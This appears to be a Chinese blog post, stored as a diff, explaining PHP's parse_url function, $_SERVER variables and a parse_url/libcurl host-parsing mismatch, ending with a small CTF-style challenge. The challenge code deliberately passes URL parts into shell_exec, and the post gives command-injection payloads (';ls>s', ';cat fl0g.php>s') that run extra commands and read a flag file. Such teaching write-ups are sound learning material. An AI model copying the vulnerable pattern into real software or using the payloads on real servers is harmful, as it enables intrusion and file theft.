@@ -1,0 +1,79 @@
+{
+  "title": "学习parse_url函数",
+  "date": "2025-05-06T13:11:08+08:00",
+  "lastmod": "2025-05-07T23:38:26+08:00",
+  "draft": false,
+  "url": "/2025/05/06/学习parse_url函数/",
+  "wordpress_id": 463,
+  "wordpress_source": "https://sun1028.top/2025/05/06/%e5%ad%a6%e4%b9%a0parse_url%e5%87%bd%e6%95%b0/",
+  "description": "前提 url的构成scheme://username:password@host:port/path?quer […]",
+  "categories": [
+    "Web"
+  ],
+  "tags": []
+}
+
+<h1 class="wp-block-heading">前提</h1>
+<pre class="wp-block-preformatted">url的构成<br/>scheme://username:password@host:port/path?query#fragment</pre>
+<p class="wp-block-paragraph">先上官方解释</p>
+<p class="wp-block-paragraph">parse_url — 解析 URL，返回其组成部分</p>
+<p class="wp-block-paragraph">本函数解析 URL 并返回关联数组，包含在 URL 中出现的各种组成部分。数组的元素值<em>不会</em> URL 解码。</p>
+<p class="wp-block-paragraph">本函数<strong>不是</strong>用来验证给定 URL 的有效性的，只是将其分解为下面列出的部分。也会接受不完整或无效的 URL，<strong>parse_url()</strong> 会尝试尽量正确解析</p>
+<p class="wp-block-paragraph">这种学习函数，还是要自己起个dome学习一下的</p>
+<pre class="wp-block-preformatted">&lt;?php<br/>$url='http://username:password@domain.tld/path/to/file.txt';<br/>$a=parse_url($url);<br/>var_dump($a);<br/>//array(5) {<br/>  'scheme' =&gt;<br/>  string(4) "http"<br/>  'host' =&gt;<br/>  string(10) "domain.tld"<br/>  'user' =&gt;<br/>  string(8) "username"<br/>  'pass' =&gt;<br/>  string(8) "password"<br/>  'path' =&gt;<br/>  string(17) "/path/to/file.txt"<br/>}</pre>
+<p class="wp-block-paragraph">再看一个</p>
+<pre class="wp-block-preformatted">&lt;?php<br/>$url='//upload/ss';<br/>$a=parse_url($url);<br/>var_dump($a);<br/>//array(2) {<br/>  'host' =&gt;<br/>  string(6) "upload"<br/>  'path' =&gt;<br/>  string(3) "/ss"<br/>}</pre>
+<pre class="wp-block-preformatted">&lt;?php<br/>$url='//upload?ss';<br/>$a=parse_url($url);<br/>var_dump($a);<br/>//array(2) {<br/>  'host' =&gt;<br/>  string(6) "upload"<br/>  'query' =&gt;<br/>  string(2) "ss"<br/>}<br/>//array(2) {<br/>  'host' =&gt;<br/>  string(6) "upload"<br/>  'query' =&gt;<br/>  string(2) "ss"<br/>}</pre>
+<p class="wp-block-paragraph">可以看到他的解析情况</p>
+<p class="wp-block-paragraph">其中，如果path部分为///，就会造成解析错误</p>
+<pre class="wp-block-preformatted">&lt;?php<br/>$url='///upload?ss';<br/>$a=parse_url($url);<br/>var_dump($a);<br/>//bool(false)</pre>
+<p class="wp-block-paragraph">parse_url一般会用来解析$SERVER变量</p>
+<h2 class="wp-block-heading">解释一下什么是$SERVER变量</h2>
+<pre class="wp-block-preformatted">在 Web 开发中，$_SERVER 是一个 PHP 超全局变量，它包含了服务器和执行环境的信息，具体来说，$_SERVER 是一个关联数组，其中存储了有关当前请求、脚本执行环境和服务器的各种信息。<br/>​<br/>$_SERVER 变量的内容是由 Web 服务器（如 Apache 或 Nginx）以及 PHP 解释器提供的，这些信息通常用于处理请求、获取客户端信息、了解请求的环境等</pre>
+<h3 class="wp-block-heading">常见的 <code>$_SERVER</code> 数组中的元素</h3>
+<p class="wp-block-paragraph">以下是一些 <code>$_SERVER</code> 中常用的键：</p>
+<h4 class="wp-block-heading">1. <strong><code>$_SERVER['HTTP_USER_AGENT']</code></strong></h4>
+<p class="wp-block-paragraph">这个值包含了发送请求的客户端（浏览器）的用户代理字符串，它告诉你客户端的浏览器、操作系统和其他一些信息</p>
+<pre class="wp-block-preformatted">echo $_SERVER['HTTP_USER_AGENT']; // 输出客户端的浏览器信息，如：Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/91.0.4472.124 Safari/537.36</pre>
+<h4 class="wp-block-heading">2. <strong><code>$_SERVER['REQUEST_METHOD']</code></strong></h4>
+<p class="wp-block-paragraph">此项返回请求方法，通常是 <code>GET</code>、<code>POST</code>、<code>PUT</code>、<code>DELETE</code> 等。它告诉你客户端请求数据时使用的 HTTP 方法</p>
+<pre class="wp-block-preformatted">echo $_SERVER['REQUEST_METHOD']; // 输出：GET 或 POST</pre>
+<h4 class="wp-block-heading">3. <strong><code>$_SERVER['SERVER_NAME']</code></strong></h4>
+<p class="wp-block-paragraph">这个变量包含了当前请求的服务器主机名或 IP 地址，通常是通过 <code>Host</code> HTTP 请求头提供的</p>
+<pre class="wp-block-preformatted">echo $_SERVER['SERVER_NAME']; // 输出：www.example.com</pre>
+<h4 class="wp-block-heading">4. <strong><code>$_SERVER['SERVER_ADDR']</code></strong></h4>
+<p class="wp-block-paragraph">这是服务器的 IP 地址。如果你的服务器有多个网络接口，可能会有多个 IP 地址</p>
+<pre class="wp-block-preformatted">echo $_SERVER['SERVER_ADDR']; // 输出服务器的 IP 地址</pre>
+<h4 class="wp-block-heading">5. <strong><code>$_SERVER['DOCUMENT_ROOT']</code></strong></h4>
+<p class="wp-block-paragraph">此项包含了当前 Web 根目录的绝对路径。例如，如果你在服务器上访问 <code>http://www.example.com/index.php</code>，这个变量可能指向类似 <code>/var/www/html</code> 这样的路径</p>
+<pre class="wp-block-preformatted">echo $_SERVER['DOCUMENT_ROOT']; // 输出服务器的根目录路径</pre>
+<h4 class="wp-block-heading">6. <strong><code>$_SERVER['REQUEST_URI']</code></strong></h4>
+<p class="wp-block-paragraph">这个变量包含了请求的 URI（Uniform Resource Identifier），即客户端请求的完整路径（不包括域名部分）</p>
+<pre class="wp-block-preformatted">echo $_SERVER['REQUEST_URI']; // 输出：/index.php?name=JohnDoe</pre>
+<h4 class="wp-block-heading">7. <strong><code>$_SERVER['SERVER_PROTOCOL']</code></strong></h4>
+<p class="wp-block-paragraph">它包含了请求使用的协议版本，通常是 <code>HTTP/1.1</code> 或 <code>HTTP/2</code></p>
+<pre class="wp-block-preformatted">echo $_SERVER['SERVER_PROTOCOL']; // 输出：HTTP/1.1</pre>
+<h4 class="wp-block-heading">8. <strong><code>$_SERVER['REMOTE_ADDR']</code></strong></h4>
+<p class="wp-block-paragraph">这个变量包含了客户端的 IP 地址，它是客户端发送请求时的 IP 地址。通常用于记录访问者信息或者防止恶意请求</p>
+<pre class="wp-block-preformatted">echo $_SERVER['REMOTE_ADDR']; // 输出客户端的 IP 地址</pre>
+<h4 class="wp-block-heading">9. <strong><code>$_SERVER['QUERY_STRING']</code></strong></h4>
+<p class="wp-block-paragraph">它包含了请求的查询字符串（即 URL 中 <code>?</code> 后面的部分）</p>
+<pre class="wp-block-preformatted">echo $_SERVER['QUERY_STRING']; // 输出：name=JohnDoe&amp;age=30</pre>
+<h4 class="wp-block-heading">10. <strong><code>$_SERVER['HTTP_REFERER']</code></strong></h4>
+<p class="wp-block-paragraph">它包含了当前请求的来源地址（即上一页面的 URL）。这个变量很有用，可以用来追踪用户从哪个页面链接到当前页面</p>
+<pre class="wp-block-preformatted">echo $_SERVER['HTTP_REFERER']; // 输出来源页面的 URL</pre>
+<h4 class="wp-block-heading">11. <strong><code>$_SERVER['SCRIPT_FILENAME']</code></strong></h4>
+<p class="wp-block-paragraph">它包含了当前脚本的绝对路径和文件名</p>
+<pre class="wp-block-preformatted">echo $_SERVER['SCRIPT_FILENAME']; // 输出：/var/www/html/index.php</pre>
+<h4 class="wp-block-heading">12. <strong><code>$_SERVER['REQUEST_TIME']</code></strong></h4>
+<p class="wp-block-paragraph">这个变量返回当前请求开始时的时间戳（Unix 时间戳格式），即服务器接收到请求时的时间</p>
+<pre class="wp-block-preformatted">echo $_SERVER['REQUEST_TIME']; // 输出：Unix 时间戳</pre>
+<p class="wp-block-paragraph">其中curl和parse_url解析不一致：</p>
+<pre class="wp-block-preformatted">完整url: scheme:[//[user[:password]@]host[:port]][/path][?query][#fragment]<br/>这里仅讨论url中不含'?'的情况<br/>​<br/>php parse_url：<br/>host: 匹配最后一个@后面符合格式的host<br/>​<br/>libcurl：<br/>host：匹配第一个@后面符合格式的host<br/>​<br/>如：<br/>​<br/>http://u:p@a.com:80@b.com/<br/>​<br/>php解析结果：<br/>    schema: http <br/>    host: b.com<br/>    user: u<br/>    pass: p@a.com:80<br/>libcurl解析结果：<br/>    schema: http<br/>    host: a.com<br/>    user: u<br/>    pass: p<br/>    port: 80<br/>    后面的@b.com/会被忽略掉</pre>
+<h2 class="wp-block-heading">简单的题目</h2>
+<pre class="wp-block-preformatted">&lt;?php<br/>​<br/>​<br/>error_reporting(0);<br/>if(isset($_GET['url'])){<br/>    $url = parse_url($_GET['url']);<br/>    shell_exec('echo '.$url['host'].'&gt; '.$url['path']);<br/>​<br/>}else{<br/>    highlight_file(__FILE__);<br/>}</pre>
+<p class="wp-block-paragraph">命令注入</p>
+<pre class="wp-block-preformatted">?url=//s/s;ls&gt;s<br/>?url=//s/s;cat%20fl0g.php&gt;s</pre>
+<p class="wp-block-paragraph">放到本地解析看看即可懂了</p>
+<pre class="wp-block-preformatted">&lt;?php<br/>$url='//s/s;ls&gt;s';<br/>$a=parse_url($url);<br/>var_dump($a);<br/>​<br/>#<br/>array(2) {<br/>  'host' =&gt;<br/>  string(1) "s"<br/>  'path' =&gt;<br/>  string(7) "/s;ls&gt;s"<br/>}</pre>
+
